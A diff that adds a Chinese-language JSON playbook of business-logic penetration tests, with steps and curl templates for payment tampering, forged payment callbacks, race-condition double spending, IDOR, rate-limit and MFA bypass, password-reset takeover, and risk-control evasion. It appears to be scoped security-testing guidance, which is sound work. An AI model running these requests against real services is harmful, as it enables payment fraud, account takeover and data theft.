@@ -1,0 +1,206 @@
+[
+  {
+    "title": "支付金额篡改：负数/小数/币种/运费/优惠叠加",
+    "description": "验证下单/充值/提现接口是否信任客户端传入的金额、币种、运费、优惠参数，服务端是否独立重算应付金额。",
+    "detail": "适用：电商、充值、提现、打赏、订阅等一切带金额参数的接口。步骤：1) 抓正常下单请求，记录 amount/price/total/currency/freight/coupon/discount 等全部金额字段；2) 逐字段篡改：负数、0、0.01、小数位溢出（1.0000001）、极大值、币种切换（CNY→JPY）、运费改 0、优惠叠加到超过商品价、单价与数量乘积不一致；3) 观察服务端返回的应付金额与最终支付网关金额是否一致；4) 若存在多步确认（预览→提交→支付），检查每步是否独立校验。验证：服务端返回金额随篡改变化且支付网关收到同样金额=可篡改；服务端重算或网关金额与页面不符=有校验。误报：前端改了但服务端忽略、支付网关二次校验拦截。边界：只用测试账号和最小金额，不实际完成支付或提现。",
+    "commands": [
+      "curl -sS 'https://{{TARGET}}/api/order/create' -H 'Content-Type: application/json' -H 'Cookie: {{COOKIE}}' -d '{\"sku\":\"{{SKU}}\",\"qty\":1,\"amount\":-1}' -o tamper_neg.json -w '%{http_code}\\n'",
+      "curl -sS 'https://{{TARGET}}/api/order/create' -H 'Content-Type: application/json' -H 'Cookie: {{COOKIE}}' -d '{\"sku\":\"{{SKU}}\",\"qty\":1,\"amount\":0.01,\"currency\":\"JPY\"}' -o tamper_cur.json -w '%{http_code}\\n'",
+      "jq '{code,data:{amount,pay_amount,currency,order_no}}' tamper_neg.json tamper_cur.json"
+    ],
+    "tags": ["business-logic", "payment", "amount-tamper", "ecommerce"],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://portswigger.net/web-security/logic-flaws",
+    "vuln_classes": ["business-logic"],
+    "platforms": ["web", "api", "app"],
+    "license": "CC0-1.0"
+  },
+  {
+    "title": "支付回调伪造与重放：签名缺失/时间戳/幂等",
+    "description": "验证支付回调接口是否验签、是否校验时间窗、是否幂等，能否伪造成功通知或重放旧通知刷额度。",
+    "detail": "适用：自建支付回调（/pay/notify、/callback、/webhook）或第三方支付接入。步骤：1) 找回调端点（JS bundle、源码、报错堆栈、常见路径字典）；2) 无签名直接 POST 伪造 order_no+status=success，看订单是否变已支付；3) 有签名时测试：签名算法可逆（MD5(order+key) 弱 key）、签名校验可绕过（空签名/去掉签名字段/大小写）、时间戳不校验；4) 重放已成功的回调 10 次，看余额/额度是否重复增加；5) 测试订单号可枚举（自增/时间戳），伪造他人订单。验证：伪造/重放后业务状态变化=有效；返回验签失败或幂等拦截=控制有效。误报：回调只写日志不触发业务、异步对账兜底覆盖。边界：只伪造自己的测试订单，不触碰真实用户订单。",
+    "commands": [
+      "curl -sS -X POST 'https://{{TARGET}}/api/pay/notify' -H 'Content-Type: application/json' -d '{\"order_no\":\"{{ORDER}}\",\"status\":\"success\",\"amount\":1}' -o notify_forge.json -w '%{http_code}\\n'",
+      "for i in $(seq 1 10); do curl -sS -X POST 'https://{{TARGET}}/api/pay/notify' -H 'Content-Type: application/json' -d @notify_forge.json -o /dev/null -w '%{http_code} '; done; echo",
+      "jq '{code,msg}' notify_forge.json"
+    ],
+    "tags": ["business-logic", "payment", "callback", "replay", "signature"],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://owasp.org/www-project-web-security-testing-guide/",
+    "vuln_classes": ["business-logic"],
+    "platforms": ["web", "api"],
+    "license": "CC0-1.0"
+  },
+  {
+    "title": "订单状态机跳过：未支付直发/取消后仍退款/越级流转",
+    "description": "验证订单/工单/审批的状态流转是否服务端强制，能否从 created 直接跳到 shipped/completed，或取消后仍能触发退款发货。",
+    "detail": "适用：订单、工单、审批流、退款单、提现单等一切有状态机的业务。步骤：1) 抓正常流转的每个接口（create/pay/ship/complete/cancel/refund）与状态字段；2) 对每个流转接口直接调用，跳过前置状态（未支付调 ship、已取消调 refund、已完成调 cancel）；3) 篡改请求里的 status/state 字段直接提交目标状态；4) 测试逆向流转（已完成→待支付→再支付）与并发流转（同时调 cancel 和 ship）；5) 检查退款金额是否受原订单金额约束。验证：跳过后业务状态变化或产生资金动作=有效；服务端返回状态非法=控制有效。误报：接口返回 200 但实际未变更、异步任务二次校验。边界：只操作自己的测试订单，不触发真实发货/退款。",
+    "commands": [
+      "curl -sS -X POST 'https://{{TARGET}}/api/order/{{ORDER}}/ship' -H 'Cookie: {{COOKIE}}' -o skip_ship.json -w '%{http_code}\\n'",
+      "curl -sS -X POST 'https://{{TARGET}}/api/order/{{ORDER}}/refund' -H 'Content-Type: application/json' -H 'Cookie: {{COOKIE}}' -d '{\"amount\":9999}' -o skip_refund.json -w '%{http_code}\\n'",
+      "jq '{code,msg,data:{status,refund_amount}}' skip_ship.json skip_refund.json"
+    ],
+    "tags": ["business-logic", "state-machine", "order", "workflow"],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://portswigger.net/web-security/logic-flaws",
+    "vuln_classes": ["business-logic"],
+    "platforms": ["web", "api", "app"],
+    "license": "CC0-1.0"
+  },
+  {
+    "title": "并发竞态双花：余额/库存/优惠券/提现并发扣减",
+    "description": "验证余额、库存、优惠券、提现额度在并发请求下是否原子扣减，能否用并发窗口重复消费同一份余额或券。",
+    "detail": "适用：钱包、积分、库存、优惠券、提现、抢购。步骤：1) 确认单次扣减接口与余额字段；2) 用同一账号、同一券/同一余额，并发发 20-50 个相同请求（xargs -P 或 hey/ab）；3) 观察最终余额/库存/券状态：是否只扣一次（原子）还是扣成负数/重复使用；4) 测试「先查后扣」窗口：两个请求都通过余额校验后各自扣减；5) 分布式场景测试多节点（不同 Host/不同入口）是否共享锁。验证：余额变负、券被多次使用、库存超卖=有效；只有一次成功其余返回余额不足=控制有效。误报：幂等键拦截、异步对账回滚。边界：只用自己的测试账号和最小额度，不刷真实库存。",
+    "commands": [
+      "seq 1 30 | xargs -P 30 -I{} curl -sS -X POST 'https://{{TARGET}}/api/wallet/pay' -H 'Content-Type: application/json' -H 'Cookie: {{COOKIE}}' -d '{\"amount\":1,\"idem\":\"race-{}\"}' -o race_{}.json -w '%{http_code}\\n'",
+      "curl -sS 'https://{{TARGET}}/api/wallet/balance' -H 'Cookie: {{COOKIE}}' | jq '{balance}'",
+      "grep -l '\"code\":0' race_*.json | wc -l"
+    ],
+    "tags": ["business-logic", "race-condition", "wallet", "coupon", "inventory"],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://portswigger.net/web-security/logic-flaws",
+    "vuln_classes": ["business-logic", "race-condition"],
+    "platforms": ["web", "api"],
+    "license": "CC0-1.0"
+  },
+  {
+    "title": "邀请/代理层级越权：上下级关系与佣金比例篡改",
+    "description": "验证邀请码绑定、代理树上下级关系、佣金比例是否可被越权读取或篡改，A 账号能否读写 B 账号的代理数据。",
+    "detail": "适用：邀请返利、多级代理、分销、推广联盟。步骤：1) 建 A/B 两个自建账号，A 邀请 B，记录绑定接口与关系字段（parent_id/agent_id/invite_code）；2) 用 A 的 token 读取 B 的代理数据（下级列表、佣金明细），尝试把 B 的上级改成自己或把佣金比例改成 100%；3) 枚举/遍历邀请码与 agent_id，看能否绑定到他人上级或读取他人下级；4) 测试佣金结算：自邀自（A 邀请 A）、环形邀请（A→B→A）、层级超过上限；5) 检查比例字段是否服务端校验范围（0-100、总和=100）。验证：能读他人代理数据或改比例且回读一致=有效；严格按会话隔离=控制有效。误报：仅返回脱敏昵称、比例改动需人工审核。边界：只用自建账号，不触碰真实代理数据。",
+    "commands": [
+      "curl -sS 'https://{{TARGET}}/api/agent/team?agent_id={{AGENT_B}}' -H 'Cookie: {{COOKIE_A}}' -o team_b.json -w '%{http_code}\\n'",
+      "curl -sS -X POST 'https://{{TARGET}}/api/agent/ratio' -H 'Content-Type: application/json' -H 'Cookie: {{COOKIE_A}}' -d '{\"agent_id\":\"{{AGENT_B}}\",\"ratio\":100}' -o ratio_set.json -w '%{http_code}\\n'",
+      "curl -sS 'https://{{TARGET}}/api/agent/ratio?agent_id={{AGENT_B}}' -H 'Cookie: {{COOKIE_A}}' | jq '{agent_id,ratio}'"
+    ],
+    "tags": ["business-logic", "agent", "invite", "commission", "idor"],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://owasp.org/www-project-web-security-testing-guide/",
+    "vuln_classes": ["business-logic", "idor"],
+    "platforms": ["web", "api", "app"],
+    "license": "CC0-1.0"
+  },
+  {
+    "title": "租户隔离失效：IDOR/租户上下文注入/跨租户查询",
+    "description": "验证多租户系统是否在每次查询强制带租户条件，能否通过改 id、注入 tenant_id、跨租户 token 读取他人数据。",
+    "detail": "适用：SaaS、多商户、多门店、多项目系统。步骤：1) 建两个租户（或两个项目）各放一条测试数据，记录所有资源 id；2) 用租户 A 的 token 直接请求租户 B 的资源 id（GET/PUT/DELETE 全试）；3) 在请求体/query/header 注入 tenant_id/org_id/company_id 指向 B；4) 测试列表接口的分页与过滤：能否通过参数把 B 的数据带出来；5) 测试导出/报表/搜索接口是否同样隔离；6) 测试 JWT 里的租户声明能否篡改（弱密钥/未校验）。验证：读到或改到 B 的数据=有效；返回 403/404 或空集=控制有效。误报：返回 200 但数据为空、前端过滤后端仍隔离。边界：只读测试数据，不修改他人业务数据。",
+    "commands": [
+      "curl -sS 'https://{{TARGET}}/api/resource/{{RES_B}}' -H 'Cookie: {{COOKIE_A}}' -o cross_tenant.json -w '%{http_code}\\n'",
+      "curl -sS 'https://{{TARGET}}/api/resource/list?tenant_id={{TENANT_B}}' -H 'Cookie: {{COOKIE_A}}' -o cross_list.json -w '%{http_code}\\n'",
+      "jq '{code,total:(.data|length? // 0)}' cross_tenant.json cross_list.json"
+    ],
+    "tags": ["business-logic", "multi-tenant", "idor", "isolation"],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://owasp.org/www-project-web-security-testing-guide/",
+    "vuln_classes": ["idor", "business-logic"],
+    "platforms": ["web", "api"],
+    "license": "CC0-1.0"
+  },
+  {
+    "title": "限流与配额绕过：并发窗口/多节点/参数污染",
+    "description": "验证短信、登录、验证码、导出、试错类接口的限流是否可绕过，能否突破次数配额做枚举或爆破。",
+    "detail": "适用：短信验证码、登录失败、密码找回、导出、API 配额。步骤：1) 确认限流维度（IP/账号/设备/token）与阈值；2) 并发绕过：同时发 N 个请求，看是否都通过（限流非原子）；3) 多节点绕过：不同入口 IP/不同子域/不同 CDN 节点是否共享计数；4) 参数污染：手机号加空格/大小写/区号、X-Forwarded-For 伪造、加随机参数改变 key；5) 验证码复用：同一验证码多次使用、验证码与手机号解绑、验证码可枚举；6) 时间窗绕过：跨整点/跨天重置。验证：突破阈值后仍成功=有效；稳定拦截=控制有效。误报：风控异步封号、上游网关拦截。边界：只用自己的号码和账号，不轰炸他人。",
+    "commands": [
+      "seq 1 50 | xargs -P 50 -I{} curl -sS -X POST 'https://{{TARGET}}/api/sms/send' -H 'Content-Type: application/json' -d '{\"phone\":\"{{PHONE}}\"}' -o sms_{}.json -w '%{http_code}\\n'",
+      "grep -l '\"code\":0' sms_*.json | wc -l",
+      "curl -sS -X POST 'https://{{TARGET}}/api/sms/send' -H 'X-Forwarded-For: 1.2.3.{}' -H 'Content-Type: application/json' -d '{\"phone\":\"{{PHONE}}\"}' -o /dev/null -w '%{http_code}\\n'"
+    ],
+    "tags": ["business-logic", "rate-limit", "sms", "bruteforce", "bypass"],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://owasp.org/www-project-web-security-testing-guide/",
+    "vuln_classes": ["business-logic", "rate-limit"],
+    "platforms": ["web", "api", "app"],
+    "license": "CC0-1.0"
+  },
+  {
+    "title": "试用/会员权益复用：多账号/换绑/注销重注册",
+    "description": "验证试用期、会员权益、新人礼是否只按 user_id 判定，换账号/手机号/设备/支付工具后能否重复领取。",
+    "detail": "适用：SaaS 试用、会员订阅、新人礼、首单优惠。步骤：1) 账号 A 领取权益，记录判定依据（user_id/手机号/设备/实名/支付工具）；2) 账号 B 逐项更换一个维度后尝试领取；3) 测试注销后重注册、换绑手机号、解绑再绑、同设备多账号；4) 测试权益到期时间能否篡改（改客户端时间/改到期字段）；5) 测试降级/升级路径：付费会员降级后权益是否残留。验证：单维度可重置=可复用；多维度关联或人工审核=控制有效。误报：活动规则允许家庭成员各领一次、权益不可提现。边界：只用自建账号和测试权益。",
+    "commands": [
+      "curl -sS -X POST 'https://{{TARGET}}/api/trial/claim' -H 'Cookie: {{COOKIE_A}}' -o trial_a.json -w '%{http_code}\\n'",
+      "curl -sS -X POST 'https://{{TARGET}}/api/trial/claim' -H 'Cookie: {{COOKIE_B}}' -H 'X-Device-Id: {{DEVICE_A}}' -o trial_b.json -w '%{http_code}\\n'",
+      "jq '{code,msg,expire_at}' trial_a.json trial_b.json"
+    ],
+    "tags": ["business-logic", "trial", "membership", "abuse"],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://portswigger.net/web-security/logic-flaws",
+    "vuln_classes": ["business-logic"],
+    "platforms": ["web", "api", "app"],
+    "license": "CC0-1.0"
+  },
+  {
+    "title": "密码重置逻辑缺陷：token 可预测/复用/无绑定",
+    "description": "验证找回密码的 token/验证码是否可预测、可复用、与账号无绑定，能否重置他人密码。",
+    "detail": "适用：忘记密码、邮箱验证、短信找回。步骤：1) 触发自己账号的找回流程，记录 token/验证码/链接结构与有效期；2) 测试可预测性：token 是时间戳/MD5(手机号)/自增/短随机，验证码是否 4-6 位可爆破；3) 测试绑定：A 的 token 能否用于 B 的账号（改请求里的 account/phone）；4) 测试复用：同一 token 用两次、验证成功后仍可用；5) 测试 Host 头注入：重置链接域名是否取自 Host 头（可劫持到攻击者域）；6) 测试响应泄露：接口是否直接返回 token/验证码。验证：能重置他人密码或 token 可预测=有效；一次性且绑定账号=控制有效。误报：token 有效但需二次验证、风控拦截异地。边界：只重置自己的测试账号。",
+    "commands": [
+      "curl -sS -X POST 'https://{{TARGET}}/api/auth/forgot' -H 'Content-Type: application/json' -d '{\"account\":\"{{ACCOUNT}}\"}' -o forgot.json -w '%{http_code}\\n'",
+      "jq '{code,msg,token,reset_url}' forgot.json",
+      "curl -sS -X POST 'https://{{TARGET}}/api/auth/reset' -H 'Content-Type: application/json' -d '{\"account\":\"{{ACCOUNT_B}}\",\"token\":\"{{TOKEN_A}}\",\"password\":\"Test@12345\"}' -o reset_cross.json -w '%{http_code}\\n'"
+    ],
+    "tags": ["business-logic", "password-reset", "token", "account-takeover"],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://owasp.org/www-project-web-security-testing-guide/",
+    "vuln_classes": ["business-logic", "auth"],
+    "platforms": ["web", "api"],
+    "license": "CC0-1.0"
+  },
+  {
+    "title": "MFA 绕过：响应篡改/备用码枚举/会话未升级",
+    "description": "验证二次验证是否服务端强制，能否跳过 MFA 步骤直接拿到已认证会话，或枚举/复用备用码。",
+    "detail": "适用：登录二次验证、支付密码、操作二次确认。步骤：1) 正常登录到 MFA 步骤，记录会话 cookie/token 与 MFA 接口；2) 直接跳过 MFA 接口访问需要认证的业务接口，看是否已授权；3) 篡改 MFA 响应：success=true、code=0、跳过校验字段；4) 测试备用码：是否可枚举、是否一次性、错误次数是否限流；5) 测试降级：删除 MFA 参数/传空/传旧版本字段；6) 测试会话升级时机：MFA 前是否已发正式 token。验证：跳过 MFA 后能访问业务=有效；MFA 前 token 为受限态=控制有效。误报：前端跳过但后端 401、风控异地拦截。边界：只用自己的账号。",
+    "commands": [
+      "curl -sS -X POST 'https://{{TARGET}}/api/auth/login' -H 'Content-Type: application/json' -d '{\"account\":\"{{ACCOUNT}}\",\"password\":\"{{PASSWORD}}\"}' -o login_step1.json -w '%{http_code}\\n'",
+      "curl -sS 'https://{{TARGET}}/api/user/profile' -H 'Cookie: {{PRE_MFA_COOKIE}}' -o pre_mfa_profile.json -w '%{http_code}\\n'",
+      "jq '{code,data:{mfa_required,user_id}}' login_step1.json pre_mfa_profile.json"
+    ],
+    "tags": ["business-logic", "mfa", "auth-bypass", "session"],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://owasp.org/www-project-web-security-testing-guide/",
+    "vuln_classes": ["business-logic", "auth"],
+    "platforms": ["web", "api", "app"],
+    "license": "CC0-1.0"
+  },
+  {
+    "title": "导出/报表越权：分页全量/字段过滤失效/异步任务串号",
+    "description": "验证导出、报表、搜索接口是否受数据权限约束，能否通过分页/参数/异步任务 id 拿到全量或他人数据。",
+    "detail": "适用：数据导出、报表中心、搜索、批量下载。步骤：1) 用普通账号调用导出接口，记录返回字段与条数；2) 改分页参数（page_size=99999、page=0）拉全量；3) 改过滤条件（部门/门店/租户/时间范围）指向无权范围；4) 检查字段级权限：导出是否包含手机号/身份证/余额等敏感列；5) 异步导出测试：任务 id 是否可枚举、能否下载他人导出文件、下载链接是否带鉴权；6) 测试导出文件的临时 URL 是否可猜测/无过期。验证：拿到超出权限的数据=有效；按会话过滤=控制有效。误报：导出异步且后台再校验、脱敏列不可改。边界：只导出测试数据，不下载真实用户数据。",
+    "commands": [
+      "curl -sS 'https://{{TARGET}}/api/export/orders?page_size=99999&page=0' -H 'Cookie: {{COOKIE}}' -o export_all.json -w '%{http_code}\\n'",
+      "curl -sS 'https://{{TARGET}}/api/export/task/{{TASK_ID}}/download' -H 'Cookie: {{COOKIE}}' -o export_task.json -w '%{http_code}\\n'",
+      "jq '{code,total:(.data|length? // 0),fields:(.data[0]|keys? // [])}' export_all.json"
+    ],
+    "tags": ["business-logic", "export", "idor", "data-leak"],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://owasp.org/www-project-web-security-testing-guide/",
+    "vuln_classes": ["business-logic", "idor"],
+    "platforms": ["web", "api"],
+    "license": "CC0-1.0"
+  },
+  {
+    "title": "审核与风控绕过：前端校验/状态字段篡改/黑名单绕过",
+    "description": "验证内容审核、提现风控、实名校验是否只在前端或可被状态字段篡改绕过，能否让违规内容/交易通过。",
+    "detail": "适用：UGC 审核、提现风控、实名认证、交易限额。步骤：1) 找到审核/风控的判定点与状态字段（audit_status/risk_level/verified）；2) 前端校验绕过：直接调后端接口提交未审核内容；3) 状态字段篡改：提交时带 audit_status=approved/risk_level=0；4) 黑名单绕过：敏感词用同音/全角/零宽字符/图片/拼音拆分；5) 提现风控：改设备/改 IP/拆单到限额以下；6) 实名：改证件号校验位、用他人证件（仅测试自建）。验证：违规内容/交易通过=有效；服务端复核拦截=控制有效。误报：异步审核事后删除、人工复核。边界：不提交真实违法内容、不实际提现。",
+    "commands": [
+      "curl -sS -X POST 'https://{{TARGET}}/api/content/publish' -H 'Content-Type: application/json' -H 'Cookie: {{COOKIE}}' -d '{\"text\":\"{{PAYLOAD}}\",\"audit_status\":\"approved\",\"risk_level\":0}' -o publish_bypass.json -w '%{http_code}\\n'",
+      "curl -sS -X POST 'https://{{TARGET}}/api/withdraw' -H 'Content-Type: application/json' -H 'Cookie: {{COOKIE}}' -d '{\"amount\":{{AMOUNT}},\"risk_level\":0}' -o withdraw_bypass.json -w '%{http_code}\\n'",
+      "jq '{code,msg,data:{status,risk_level}}' publish_bypass.json withdraw_bypass.json"
+    ],
+    "tags": ["business-logic", "audit-bypass", "risk-control", "bypass"],
+    "layer": "weakness",
+    "confidence": "observed",
+    "source": "https://owasp.org/www-project-web-security-testing-guide/",
+    "vuln_classes": ["business-logic"],
+    "platforms": ["web", "api", "app"],
+    "license": "CC0-1.0"
+  }
+]
